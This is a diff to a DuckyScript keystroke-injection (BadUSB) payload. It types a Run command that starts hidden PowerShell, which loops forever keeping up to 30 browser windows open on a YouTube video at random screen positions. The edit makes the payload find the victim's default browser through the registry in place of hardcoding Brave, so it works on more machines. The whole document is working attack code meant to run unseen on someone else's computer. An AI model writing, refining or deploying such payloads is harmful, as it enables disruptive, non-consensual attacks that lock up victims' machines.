@@ -1,5 +1,5 @@
 DELAY 1500
 GUI r
 DELAY 500
-STRING powershell -w hidden -c "$u='https://www.youtube.com/watch?v=GIXq1ntl8WE';while($true){$c=(Get-Process brave -ErrorAction SilentlyContinue|?{$_.MainWindowHandle -ne 0}).Count;if($c -lt 30){$x=Get-Random -Min 0 -Max 1200;$y=Get-Random -Min 0 -Max 500;Start-Process 'brave' -ArgumentList \"--new-window $u --window-size=700,600 --window-position=$x,$y\"};Start-Sleep -m 400}"
+STRING powershell -w hidden -c "$p=(gp 'HKCU:\Software\Microsoft\Windows\Shell\Associations\UrlAssociations\https\UserChoice').ProgId;$e=(gp \"Registry::HKEY_CLASSES_ROOT\$p\shell\open\command\").'(default)'.Split('\"')[1];$n=[io.path]::GetFileNameWithoutExtension($e);while($true){if((gps $n -ea 0|?{$_.MainWindowHandle -ne 0}).Count -lt 30){$x=random 1200;$y=random 500;start $e -ArgumentList '--new-window','https://www.youtube.com/watch?v=GIXq1ntl8WE',\"--window-size=700,600\",\"--window-position=$x,$y\"};sleep -m 400}"
 ENTER
